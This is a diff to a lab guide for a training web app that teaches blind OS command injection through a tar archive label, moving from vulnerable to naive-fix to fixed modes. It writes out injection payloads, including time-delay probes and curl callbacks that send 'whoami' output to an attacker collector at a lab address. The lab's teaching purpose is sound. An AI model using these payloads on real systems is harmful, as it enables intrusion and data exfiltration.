@@ -12,8 +12,21 @@ severity: 5
 severity_reason: Runs any command on the intranet server, without seeing the output
 guide-1-field: label
 guide-1-submit: default
+guide-2-field: label
+guide-2-submit: default
 guide-4-field: label
 guide-4-submit: default
+guide-5-field: label
+guide-5-submit: default
+guide-7-field: label
+guide-7-submit: default
+guide-1-why: The label is pasted into a `tar` command that a shell runs. `;` ends tar's command, `sleep 3` is ours, and `#` makes the rest a comment. The page shows nothing, but it answers three seconds late.
+guide-2-why: Make the server tell us: `curl` calls the attacker's collector, and `$(whoami)` puts the answer in the path. The server runs it; the page still says only "couldn't create".
+guide-3-why: The collector's Callbacks page for this mode: one row from the intranet server, `10.68.0.13`, whose path ends in `www-data`, the user the web server runs as.
+guide-4-why: The naive fix puts the archive path in double quotes, so `;` and `#` are just characters. But inside double quotes the shell still runs `$( )`: three seconds again.
+guide-5-why: The same call to the collector, inside `$( )`: no semicolon needed. The shell runs the inner `$(whoami)`, then curl.
+guide-6-why: The Callbacks page for Naive: the intranet server called back again, with `www-data` in the path.
+guide-7-why: Fixed allows only letters, digits, `-` and `_` in a label and runs tar from an argument list, with no shell: the payload is refused at once and nothing reaches the collector.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/OS_Command_Injection_Defense_Cheat_Sheet.html
 source: intranet/src/variants/cmdi-blind
 ---
@@ -42,27 +55,27 @@ comment:
 x; sleep 3 #
 ```
 
-The page says "We couldn't create the archive." (this label gives that answer in Vulnerable and in Naive alike, so the page alone tells you nothing about which one ran your command). Nothing on the page shows that anything ran. But the page took three seconds to answer: the server
-ran `sleep 3`. A yes-or-no question asked through time works for anything: `[ "$(whoami)" = root ] &&
-sleep 3` is slow only when the answer is yes.
+The page says "We couldn't create the archive." Nothing on the page shows that anything ran. But the
+page took three seconds to answer, and the trace shows why: the shell command, then `finished after
+3.0 s`. The server ran `sleep 3`. A yes-or-no question asked through time works for anything:
+`[ "$(whoami)" = root ] && sleep 3` is slow only when the answer is yes.
 
 Time is slow for reading data. Faster is to make the server send it. The attacker box runs a
-collector on the lab network, `10.68.0.20:8000`, that logs every request. Send a label that calls it
-with the output of `whoami` (the single quotes keep the attacker's own shell from running
-`$(whoami)` first):
+collector on the lab network, `10.68.0.20:8000`, that logs every request. This label calls it with
+the output of `whoami` in the path:
 
-```attacker-terminal
-curl -s -o /dev/null --data-urlencode month=2026-10 --data-urlencode 'label=x; curl -s "http://10.68.0.20:8000/c?u=$(whoami)" #' http://intranet:8080/v/cmdi-blind/vulnerable/finance/archive
+```victim
+x; curl -s http://10.68.0.20:8000/oob/vulnerable/$(whoami) #
 ```
 
-And read what came in:
+The page says "couldn't create" again. Open the collector's Callbacks page for this mode:
 
-```attacker-terminal
-curl -s http://10.68.0.20:8000/log.txt | tail -3
+```attacker-web
+loot/oob
 ```
 
-`GET /c?u=www-data`: the intranet server ran `whoami` as the Apache user and sent the answer to the
-attacker. The collector's [Loot page](http://{{collector}}/) shows the same line.
+One row, from `10.68.0.13` (the intranet server), with the path `/oob/vulnerable/www-data`: the server
+ran `whoami` as the Apache user and sent the answer to the attacker.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`) and send `x; sleep 3 #` again. The answer is
 fast now, and it is "We couldn't create the archive." The developer put the archive's path in double
@@ -74,21 +87,29 @@ quotes the shell still runs `$( )`:
 $(sleep 3)
 ```
 
-Three seconds again. And the same out-of-band call, without a semicolon:
+Three seconds again (`finished after 3.0 s` in the trace). And the same out-of-band call, without a
+semicolon:
 
-```attacker-terminal
-curl -s -o /dev/null --data-urlencode month=2026-10 --data-urlencode 'label=$(curl -s http://10.68.0.20:8000/c?u=$(whoami))' http://intranet:8080/v/cmdi-blind/naive/finance/archive
+```victim
+$(curl -s http://10.68.0.20:8000/oob/naive/$(whoami))
 ```
 
-```attacker-terminal
-curl -s http://10.68.0.20:8000/log.txt | tail -3
+```attacker-web
+loot/oob
 ```
 
-`GET /c?u=www-data` once more.
+`/oob/naive/www-data` from `10.68.0.13`, once more.
 
-**3. Fixed.** Switch to *Fixed* (press `3`) and try every label above. Each one is answered at once
-with "Use letters, digits, - and _ in the label.", and nothing reaches the collector. `october-close`
-still gives a ready archive. The trace shows tar as an argument list, marked `(no shell)`.
+**3. Fixed.** Switch to *Fixed* (press `3`) and try the first label again:
+
+```victim
+x; sleep 3 #
+```
+
+It is answered at once with "Use letters, digits, - and _ in the label.", and so is every label
+above; nothing reaches the collector. `october-close` still gives a ready archive. The trace shows tar
+as an argument list, marked `(no shell)`. The collector's [Loot page](http://{{collector}}/) lists
+everything it logged, in every mode.
 
 ## Why
 
